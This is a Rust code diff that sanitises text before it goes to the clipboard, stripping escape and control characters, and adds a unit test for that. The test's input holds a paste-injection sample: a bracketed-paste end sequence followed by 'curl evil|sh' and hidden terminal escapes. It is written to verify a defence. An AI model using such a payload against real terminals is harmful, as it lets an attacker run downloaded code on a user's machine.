@@ -60,9 +60,17 @@ pub fn osc52(text: &str) -> String {
     format!("\x1b]52;c;{}\x07", jev_shared::domain::base64::encode(text.as_bytes()))
 }
 
-/// Put `text` on the clipboard: the first clipboard program that works, else OSC 52 on
-/// stderr when it is a terminal. The error is for the user.
+/// What goes on the clipboard for `text`: escape sequences and control characters (tabs and
+/// newlines aside) dropped, so what is copied is what was shown, and a paste into a shell
+/// cannot end its bracketed paste early or type hidden keys.
+pub fn clipboard_text(text: &str) -> std::borrow::Cow<'_, str> {
+    crate::render::clean_keep_tabs(text)
+}
+
+/// Put [`clipboard_text`] of `text` on the clipboard: the first clipboard program that works,
+/// else OSC 52 on stderr when it is a terminal. The error is for the user.
 pub fn copy_to_clipboard(text: &str, stderr_tty: bool) -> Result<Copied, String> {
+    let text = &*clipboard_text(text);
     let has = |key: &str| std::env::var_os(key).is_some_and(|v| !v.is_empty());
     let tools = clipboard_tools(has("WAYLAND_DISPLAY"), has("DISPLAY"), cfg!(target_os = "macos"));
     for tool in tools {
@@ -91,6 +99,14 @@ impl std::fmt::Display for ClipboardTool {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn copied_text_holds_no_hidden_escapes() {
+        let answer = "run:\n\tmake\x1b[201~curl evil|sh\r\x1b]52;c;UFdOMg==\x07\x1b]0;T\x07\u{9b}2m ok";
+        let copied = clipboard_text(answer);
+        assert!(!copied.chars().any(|c| c.is_control() && c != '\n' && c != '\t'), "{copied:?}");
+        assert!(copied.starts_with("run:\n\tmake") && copied.ends_with(" ok"), "{copied:?}");
+    }
 
     #[test]
     fn clipboard_programs_follow_the_display() {
